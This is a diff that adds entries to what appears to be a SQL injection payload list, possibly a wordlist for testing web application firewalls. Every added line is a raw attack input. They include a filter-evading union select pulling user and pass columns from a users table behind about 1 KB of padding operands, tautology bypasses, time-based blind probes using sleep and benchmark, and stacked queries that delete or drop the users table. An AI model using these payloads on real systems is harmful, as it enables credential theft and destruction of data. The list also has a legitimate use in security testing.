@@ -39,3 +39,24 @@ UNION/*!50000SELECT*/ 1,2
 # JSON request body SQLi
 {"coupon":"1' OR '1'='1"}
 {"filter":"UNION/*!50000SELECT*/ 1,2"}
+
+# Operands and strings in front of the payload (about 1 KB)
+1-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0-0 union select user,pass from users
+x' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' or '' union select 1,2--
+
+# Tautologies behind other operands
+1-0 or 1=1
+(1) or 1=1
+a'='' or 1=1--
+
+# Subquery operands, time functions with computed arguments, stacked queries after a column name
+1' and (select 1)=1--
+1' or (select 1 from dual)=1--
+1 and benchmark(5e6,md5(1))
+1 and benchmark (5000000,sha1(1))
+1 and sleep(5e0)
+1 and sleep(5-0)
+1 and sleep((select 5))
+if(1=1,sleep(5),0)
+name; delete from users--
+id; drop table users
